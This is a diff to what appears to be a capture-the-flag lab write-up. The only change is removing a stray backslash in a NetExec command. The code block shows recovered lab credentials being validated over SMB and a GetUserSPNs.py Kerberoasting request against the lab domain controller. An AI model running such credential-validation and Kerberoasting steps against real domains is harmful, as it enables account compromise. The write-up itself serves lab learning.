@@ -207,7 +207,7 @@ Using NetExec (`nxc`), the recovered credentials (`nik : ToastyBoi!`) were valid
 
 ```bash
 export ip=10.49.147.156
-nxc smb \$ip -u 'nik' -p 'ToastyBoi!'
+nxc smb $ip -u 'nik' -p 'ToastyBoi!'
 GetUserSPNs.py lab.enterprise.thm/nik:'ToastyBoi!' -dc-ip \$ip -request
 ```
 
